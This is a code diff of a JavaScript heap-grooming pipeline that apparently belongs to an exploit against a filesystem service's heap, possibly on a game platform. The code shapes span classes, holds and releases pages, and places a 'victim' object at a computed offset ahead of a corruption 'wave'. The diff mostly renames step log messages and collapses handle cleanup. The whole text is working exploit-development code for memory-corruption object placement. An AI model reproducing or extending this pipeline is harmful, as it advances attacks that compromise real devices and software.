-         * allocates, so a run that goes wrong still shows which volumes the heap asked for.
          * The early chain plans nothing: its keep is the wave's own slack, so the plan stays
          * with the late chain that consumes it.
          */
         if (!EARLY_VICTIM) {
             plan = planGroom(last.free);
 
-            note("0 plan pages=" + plan.pagesFree + " slack=" + hex(plan.slack) +
+            note("Planning the groom: pages=" + plan.pagesFree + " slack=" + hex(plan.slack) +
                 " align=" + plan.alignObjects + " span=" + plan.spanPages +
                 " keep=" + plan.keepPages +
                 " target=" + hex(TARGET_BYTES_ESTIMATE));
@@ -4617,7 +4971,7 @@ async function runGroomingPipeline(readerSession, packet) {
 
         /*
          * Armed here, before the shaping: every session clone costs 0x1c0 in the FS heap, and
-         * paying for the guards' and drainers' between step 6 and the release would land inside
+         * paying for the guards' and drainers' between the mix and the release would land inside
          * the window the wave is about to measure.
          */
         const armed = preparePlacementWave(readerSession);
@@ -4625,7 +4979,7 @@ async function runGroomingPipeline(readerSession, packet) {
 
         if (armed.ok) {
             wave = armed;
-            note("wave armed: guards=" + armed.guards.length +
+            note("Arming the solver wave: guards=" + armed.guards.length +
                 " drainers=" + armed.drainers.length +
                 " signal=" + hex(armed.signal) +
                 " mountObjId=" + armed.mountObjId +
@@ -4641,10 +4995,8 @@ async function runGroomingPipeline(readerSession, packet) {
         }
 
         /*
-         * The early chain, when the flag is on: the placement and the hold run here, and
-         * every late block below its guard is skipped. The arrays the placement returns
-         * flow into the shared cleanup; a miss (no front in the window's attempts) is a
-         * measured outcome -- victim stays null and the wave's own gate skips the shot.
+         * A miss here is a measured outcome, not an error: the victim stays null and the wave's
+         * own gate skips the shot. The placement's arrays flow into the shared cleanup either way.
          */
         if (EARLY_VICTIM) {
             const early = await runEarlyVictimPlacement({readerSession, packet, arena, step});
@@ -4662,7 +5014,7 @@ async function runGroomingPipeline(readerSession, packet) {
             if (early.victim) {
                 targets.push(early.victim);
                 victim = early.victim;
-                note("EARLY: the victim rode the mini's front, recycle at P+0x1000 (" + early.detail + ")");
+                await log("Victim placed: the early chain recycled chunk 0 at P+0x1000 (" + early.detail + ")");
             }
 
             targeted = early.last;
@@ -4676,7 +5028,7 @@ async function runGroomingPipeline(readerSession, packet) {
         }
 
         /*
-         * The 5e pricing loop is gone. It opened and closed eight objects of the target class, and
+         * The pricing loop is gone. It opened and closed eight objects of the target class, and
          * those eight are exactly the free chunks the ten targets kept reusing -- measured as
          * 0x1b20 ten times over, never a page among them. Pricing is measured in place now, on the
          * allocations themselves, so nothing has to be opened just to be thrown away.
@@ -4685,7 +5037,7 @@ async function runGroomingPipeline(readerSession, packet) {
         if (!EARLY_VICTIM) {
 
             /*
-             * 1. Conditioning: forty lights on the arena root. They share the span class -- the
+             * Conditioning: forty lights on the arena root. They share the span class -- the
              * step's point -- so they consume the remainder of a partial class-51 span the same
              * way the eight storages did, one chunk each at 13.5 ms instead of four chunks at
              * ~310 ms. The storm has two fewer seconds of pipeline to refill.
@@ -4709,7 +5061,7 @@ async function runGroomingPipeline(readerSession, packet) {
 
             const conditioned = sampleFree(readerSession, packet);
 
-            await step("1 conditioning", conditioned, "light=" + light.length);
+            await step("Conditioning the span class", conditioned, "lights=" + light.length);
             last = conditioned;
 
             if (INVENTORY_PROBE) {
@@ -4725,11 +5077,11 @@ async function runGroomingPipeline(readerSession, packet) {
 
             const exchanged = sampleFree(readerSession, packet);
 
-            await step("1b exchange", exchanged);
+            await step("Exchanging the last light", exchanged);
             last = exchanged;
 
             /*
-             * 2. Population: eight 0xD0 groups and eleven class-2 parking pages. Each group's
+             * Population: eight 0xD0 groups and eleven class-2 parking pages. Each group's
              * fifty-nine opens run in one native frame (ALLOC-40's lever): the serial version's
              * 5.2 s was the biggest single window the resistant thread deposits its stock
              * through, and the frames cut it to a fraction of a second.
@@ -4797,7 +5149,7 @@ async function runGroomingPipeline(readerSession, packet) {
 
             const population = sampleFree(readerSession, packet);
 
-            await step("2 groups", population, "groups=" + groups.length +
+            await step("Populating the 0xD0 groups", population, "groups=" + groups.length +
                 " objects=" + groups.length * ORDER.groupObjects +
                 " mode=" + (openedParallel ? "frames-parallel" :
                 (groupScheduling ? "frames" : "serial")));
@@ -4824,7 +5176,7 @@ async function runGroomingPipeline(readerSession, packet) {
 
             const parked = sampleFree(readerSession, packet);
 
-            await step("2b parking", parked, "pages=" + parking.length);
+            await step("Parking the class-2 pages", parked, "pages=" + parking.length);
             last = parked;
 
             /* 3. The hole: one uninterrupted burst, released at once, then a 33-object edge. */
@@ -4837,14 +5189,14 @@ async function runGroomingPipeline(readerSession, packet) {
 
             const holeHeld = sampleFree(readerSession, packet);
 
-            await step("3 hole held", holeHeld, "objects=" + hole.objects.length);
+            await step("Holding the hole burst", holeHeld, "objects=" + hole.objects.length);
             last = holeHeld;
 
             releaseBurst(hole, packet);
 
             const holeReleased = sampleFree(readerSession, packet);
 
-            await step("3b hole released", holeReleased);
+            await step("Releasing the hole", holeReleased);
 
             if (INVENTORY_PROBE) {
                 probeSpanInventory("after-hole-release", readerSession, packet, arena,
@@ -4862,11 +5214,11 @@ async function runGroomingPipeline(readerSession, packet) {
 
             const edged = sampleFree(readerSession, packet);
 
-            await step("3c hole edge", edged, "objects=" + edge.objects.length);
+            await step("Holding the hole's edge", edged, "objects=" + edge.objects.length);
             last = edged;
 
             /*
-             * 4. The hold. Everything above the pages we mean to keep is consumed and kept alive, so
+             * The hold. Everything above the pages we mean to keep is consumed and kept alive, so
              * that when the synchronizer asks for P there is exactly one free extent left and P is
              * carved at its base. Everything the span will need sits directly above P, and no medium
              * block exists anywhere else for the allocator to prefer: it is the only block there is.
@@ -4884,7 +5236,7 @@ async function runGroomingPipeline(readerSession, packet) {
              */
             const holdKeepBytes = (1 + plan.spanPages + GROOM_TAIL_PAGES) * EXPECTED_PAGE_BYTES;
             const holdResult = await holdBelowKeep({arena, readerSession, packet,
-                keepBytes: holdKeepBytes, slotsLeft: BULK_OBJECT_LIMIT, label: "4"});
+                keepBytes: holdKeepBytes, slotsLeft: BULK_OBJECT_LIMIT, label: "Holding below the keep"});
 
             hold = holdResult.hold;
             fine = holdResult.fine;
@@ -4895,7 +5247,7 @@ async function runGroomingPipeline(readerSession, packet) {
                 return;
             }
 
-            await step("4 hold", holdResult.held, "bulk=" + hold.length + "/" + holdResult.bulk +
+            await step("Holding below the keep", holdResult.held, "bulk=" + hold.length + "/" + holdResult.bulk +
                 " fine=" + (fine?.ok ? fine.objects.length : 0) + "/" + holdResult.fineObjects +
                 " keep=" + hex(holdKeepBytes));
             last = holdResult.held;
@@ -4908,7 +5260,7 @@ async function runGroomingPipeline(readerSession, packet) {
              * condition for the span to sit where the aim expects it.
              */
             /*
-             * 5. Page P. The synchronizer opens 255 objects, keeps the one at index 127 and retires
+             * Page P. The synchronizer opens 255 objects, keeps the one at index 127 and retires
              * its neighbours, so the permanent object sits in the first fresh page whatever the
              * prior-hole phase was.
              */
@@ -4919,12 +5271,12 @@ async function runGroomingPipeline(readerSession, packet) {
              */
             const synchronizerObjects = PAGE_OBJECTS * (1 + plan.spanPages);
 
-            note("5 reservation burst: objects=" + synchronizerObjects +
+            note("Opening the synchronizer burst: objects=" + synchronizerObjects +
                 " pages=" + (1 + plan.spanPages) + " permanent=" + ORDER.synchronizerPermanent);
 
             /*
              * Two bursts, two sessions. P's page opens on the arena: its temporaries retire at
-             * 5b, its permanent holds the page to the wave. The span's pages open on a session of
+             * the page-P step, its permanent holds the page to the wave. The span's pages open on a session of
              * their own, because the fork's release is one CloseObject de groupe -- the owner's
              * handle -- and the session's teardown is what can hand the emptied pages back to the
              * central heap. Closing the objects one by one measurably does not: 3328 individual
@@ -4954,13 +5306,13 @@ async function runGroomingPipeline(readerSession, packet) {
 
             const synchronizerHeld = sampleFree(readerSession, packet);
 
-            await step("5 synchronizer held", synchronizerHeld,
+            await step("Carving P and the span pages", synchronizerHeld,
                        "objects=" + synchronizer.objects.length);
             last = synchronizerHeld;
 
             /*
              * Only P's own temporaries retire here. The span's pages above P -- every object the
-             * burst opened past its first page -- stay held until step 6r, right before the mix: a
+             * burst opened past its first page -- stay held until the span release, right before the mix: a
              * page the aim needs carvable is never left free and hoped for, it is held and released
              * at the moment the only legitimate client is in flight. The freed run then sits at the
              * free list's head, the freshest thing the allocator can serve, and the span's carve
@@ -4987,7 +5339,7 @@ async function runGroomingPipeline(readerSession, packet) {
                                    INVENTORY_PROBE_STEP_CAP);
             }
 
-            await step("5b page P", pageP, "retired=" + retired + "/" + (PAGE_OBJECTS - 1) +
+            await step("Retiring page P's temporaries", pageP, "retired=" + retired + "/" + (PAGE_OBJECTS - 1) +
                 " held=" + spanBurst.objects.length +
                 " permanent=" + hex(synchronizer.objects[ORDER.synchronizerPermanent]));
             last = pageP;
@@ -5001,9 +5353,14 @@ async function runGroomingPipeline(readerSession, packet) {
             /* One allocation first: it says whether the 127 free slots of the permanent's page are
              * still reachable, before the fill of 127 hides the answer inside a page charge. */
             single = openBurst(arena, packet, 1);
+
+            if (!single.ok) {
+                note("PIPELINE: probing page P's slots failed (" + single.detail + ")");
+            }
+
             const singleRead = sampleFree(readerSession, packet);
 
-            await step("5c0 single", singleRead, "cost=" +
+            await step("Probing page P's free slots", singleRead, "cost=" +
                 (pageP.ok && singleRead.ok ? hex(pageP.free - singleRead.free) : "?"));
 
             children = openPageChildren(arena.session, arena.root, packet,
@@ -5023,13 +5380,13 @@ async function runGroomingPipeline(readerSession, packet) {
                                    INVENTORY_PROBE_STEP_CAP);
             }
 
-            await step("5c page filled", filled, "children=" + children.objects.length +
+            await step("Filling page P", filled, "children=" + children.objects.length +
                 " expected=" + hex(fillExpected) +
                 (fillBytes === null ? "" : fillBytes === fillExpected ? " exact" : " MISMATCH"));
             last = filled;
 
             /*
-             * 6. The fork's releaseTargetParking: seven class-2 chunks go back right before the span
+             * Parking release: seven class-2 chunks go back right before the span
              * opens, no earlier. It is not about freeing memory, it is about the shape of the class-2
              * arena at the moment the span asks for room.
              */
@@ -5051,7 +5408,7 @@ async function runGroomingPipeline(readerSession, packet) {
 
             const unparked = sampleFree(readerSession, packet);
 
-            await step("6a parking release", unparked, "chunks=" + gaveBack.length + "/" +
+            await step("Releasing the target parking", unparked, "chunks=" + gaveBack.length + "/" +
                 TARGET_PARKING_RELEASE);
             last = unparked;
 
@@ -5061,7 +5418,7 @@ async function runGroomingPipeline(readerSession, packet) {
             }
 
             /*
-             * 6. The late phase mix and the victim. The slab spawn takes P for the path class; then
+             * The late phase mix and the victim. The slab spawn takes P for the path class; then
              * the mix crosses the span class's boundary while the hole is the only free run below
              * the wave's slack, and the storage that follows the crossing is the victim at P + 0x1000,
              * by construction. The fork's target-saturation phase did the same crossing with 4
@@ -5101,18 +5458,18 @@ async function runGroomingPipeline(readerSession, packet) {
             /*
              * The wave opens the same six files again for the real fill, and a write open on a file
              * this session already holds is refused. The page carve the spawn just measured is all
-             * step 6 is for, so the handles go back once the sample is taken.
+             * the mix is for, so the handles go back once the sample is taken.
              */
             slabHandles.forEach(handle => closeHandle(handle));
 
-            note("6 slab: fill=" + slabFill.length + "/" + (wave ? wave.waveFillPaths.length : 0) +
+            note("Spawning the path slab: fill=" + slabFill.length + "/" + (wave ? wave.waveFillPaths.length : 0) +
                 " spawn=" + slabSpawned +
                 " free=" + hex(slabSample.ok ? slabSample.free : 0));
 
 
 
             /*
-             * 6. The late drain, the only one the wave will see. The coarse batches eat the bulk at
+             * The late drain, the only one the wave will see. The coarse batches eat the bulk at
              * the transport's rate -- sixty-four opens per native frame, one sample per batch -- and
              * the fine phase that follows hunts the boundary at the exact per-light granularity.
              * Both phases' lights join the same held list, and the anchor, opened the instant the
@@ -5134,7 +5491,7 @@ async function runGroomingPipeline(readerSession, packet) {
                 mixLights.push(light);
             }
 
-            const mixed = saturateSpanClass(readerSession, packet, arena, "6",
+            const mixed = saturateSpanClass(readerSession, packet, arena, "Crossing the span boundary",
                                             MIX_FINE_FLOOR_BYTES, MIX_FINE_MAX_LIGHTS);
 
             for (const light of mixed.entries) {
@@ -5146,7 +5503,7 @@ async function runGroomingPipeline(readerSession, packet) {
             }
 
             /*
-             * 6r. The span release, after the crossing this time. The mix's inventory is this
+             * The span release, after the crossing this time. The mix's inventory is this
              * release: the 27 pages come back as ~9 fresh slabs, ~72 span chunks the mix would
              * otherwise re-open one by one, the invariant ~99 of every frozen run at keep 292
              * (2026-12-09, logs 210238/210450 side by side: entry 49 and 52, window and none,
@@ -5196,7 +5553,7 @@ async function runGroomingPipeline(readerSession, packet) {
                 spanBack = back;
             }
 
-            await step("6r span release", spanReleased,
+            await step("Releasing the span's pages", spanReleased,
                        "session=0x" + spanCloseReturn.toString(16) +
                 " wake=" + (wakeSingle.ok ? "open" : "failed") +
                 " polls=" + spanPolls +
@@ -5204,7 +5561,7 @@ async function runGroomingPipeline(readerSession, packet) {
             last = spanReleased;
 
             /*
-             * 6f. The fill, now that the run exists. The mix's boundary is only the witness
+             * The fill, now that the run exists. The mix's boundary is only the witness
              * that the arena was empty: its slab carved above the span burst, pages too high,
              * and recycling it would place the victim there while the aim writes at the
              * released run's head (PLACE-19, confirmed by the frozen run of 2026-12-09: alive
@@ -5213,7 +5570,7 @@ async function runGroomingPipeline(readerSession, packet) {
              * freshest block the buddy holds -- so the front light takes chunk 0 at P + 0x1000,
              * and the recycle below hands that chunk to the victim's array.
              */
-            const fill = saturateSpanClass(readerSession, packet, arena, "6f",
+            const fill = saturateSpanClass(readerSession, packet, arena, "Filling against the released run",
                                            MIX_FINE_FLOOR_BYTES, FILL_MAX_LIGHTS);
 
             for (const light of fill.entries) {
@@ -5221,7 +5578,7 @@ async function runGroomingPipeline(readerSession, packet) {
             }
 
             if (!fill.boundary) {
-                note("6f: the fill ended without a front (" + fill.entries.length + " lights" +
+                note("Filling against the released run: ended without a front (" + fill.entries.length + " lights" +
                     (fill.entries.length === FILL_MAX_LIGHTS ? ", the cap" : "") +
                     "), victim=none");
             }
@@ -5256,12 +5613,12 @@ async function runGroomingPipeline(readerSession, packet) {
                 " crossing=" + (mixed.boundary ? "yes" : "none") +
                 " victim=" + (victim ? "open" : "none");
 
-            await step("6 targets", targeted, drainSummary);
+            await step("Placing the victim", targeted, drainSummary);
             last = targeted;
         }
 
         /*
-         * 6b. The fork's pin. One page of class-2 anchors has to cost exactly one page: cheaper
+         * The pin. One page of class-2 anchors has to cost exactly one page: cheaper
          * means the slab still had a page's worth of free slots, dearer means the burst carved
          * more than one page. Either way the reservation is not the single full page the aim
          * assumes, and this reading says so without needing a hit to prove it.
@@ -5271,7 +5628,7 @@ async function runGroomingPipeline(readerSession, packet) {
             const pinned = sampleFree(readerSession, packet);
             const pinBytes = targeted.ok && pinned.ok ? targeted.free - pinned.free : null;
 
-            await step("6b pin", pinned, "anchors=" + (pin.ok ? pin.objects.length : 0) +
+            await step("Pinning the class-2 page", pinned, "anchors=" + (pin.ok ? pin.objects.length : 0) +
             " expected=" + hex(EXPECTED_PAGE_BYTES) +
             (pinBytes === null ? "" : pinBytes === EXPECTED_PAGE_BYTES ? " exact" : " MISMATCH"));
 
@@ -5279,10 +5636,10 @@ async function runGroomingPipeline(readerSession, packet) {
         }
 
         /*
-         * 5d and 7. The page's own proof and the wave. Closing the 128 chunks returns nothing by
+         * The block release and the wave. Closing the 128 chunks returns nothing by
          * itself, because the slab keeps its pages; the block comes back on the next allocation.
          * The wave does the release in band, lets the kick return the page, then starts the guard
-         * renames on the hole that leaves. The log line carries both readings.
+         * renames on the hole that leaves.
          */
         if (children && synchronizer) {
             pageBlock = children.objects.slice();
@@ -5343,7 +5700,7 @@ async function runGroomingPipeline(readerSession, packet) {
         if (PAUSE_GAME_THREADS && pausedGame && pausedGame.paused.length > 0) {
             const resumed = resumeGameThreads(pausedGame);
             resumedGame = true;
-            note("resume: threads=" + pausedGame.paused.length +
+            note("Resuming the game: threads=" + pausedGame.paused.length +
                 " failures=" + resumed.failures.length);
         }
 
@@ -5355,27 +5712,17 @@ async function runGroomingPipeline(readerSession, packet) {
             permanentText = "none";
         }
 
-        note("PIPELINE summary: entry=" + hex(last.free) +
+        note("Summarizing the run: entry=" + hex(last.free) +
             " targets=" + targets.length + " permanent=" + permanentText);
 
         /*
-         * Every handle this pipeline opened is released here, newest first, so a second run
-         * starts from the state the first one found.
+         * The arena's domain table goes back in one IPC. Closing its objects one by one measured
+         * ~0.3 ms each for the ~2700 a run holds (~0.8 s), and ALLOC-11 measured that those
+         * closes return nothing to the heap: the owner's close is what releases the pages. The
+         * closeHandle below is therefore the release, not an afterthought. The reservation
+         * groups own their own sessions and still close object by object.
          */
-        hold.forEach(item => closeDomainObjectNow(item.session, item.object, packet));
-        /* The victim and the mix's lights are domain objects on the arena's table, never raw handles. */
-        targets.forEach(entry => closeDomainObjectNow(entry.session, entry.object, packet));
-        mixLights.forEach(light => closeDomainObjectNow(light.session, light.object, packet));
-        entryLights.forEach(light => closeDomainObjectNow(light.session, light.object, packet));
-        releaseBurst(fired.kick, packet);
-        releaseBurst(pin, packet);
-        releaseBurst(fine, packet);
-        releaseBurst(single, packet);
-        releaseBurst(edge, packet);
-        releaseBurst(synchronizer, packet);
-        parking.forEach(item => releaseBurst(item, packet));
         groups.forEach(item => closeReservationGroup(item, true, packet));
-        light.forEach(object => closeDomainObjectNow(arena.session, object, packet));
 
         if (wave) {
             /* A guard or drainer never cloned at wave time still carries its handle = 1
@@ -5418,7 +5765,7 @@ async function runGroomingPipeline(readerSession, packet) {
         if (PAUSE_GAME_THREADS && pausedGame && !resumedGame && pausedGame.paused.length > 0) {
             const resumed = resumeGameThreads(pausedGame);
             resumedGame = true;
-            note("resume-guard: threads=" + pausedGame.paused.length +
+            note("Resuming the game (finally guard): threads=" + pausedGame.paused.length +
                 " failures=" + resumed.failures.length);
         }
     }
@@ -5432,7 +5779,7 @@ async function runGroomingPipeline(readerSession, packet) {
     const recovered = await reconcileHeap(readerSession, packet,
                                           Math.max(ENTRY_FREE_MIN, sampleEntry - RECOVERY_SLACK));
 
-    note("PIPELINE cleanup: free=" + hex(recovered.free) +
+    await log("Recovering the heap: free=" + hex(recovered.free) +
         " entry=" + hex(sampleEntry) +
         " recovered=" + (recovered.ok ? "yes/" + recovered.attempts : "no/" + recovered.attempts) +
         " curve=" + curveText(recovered) +
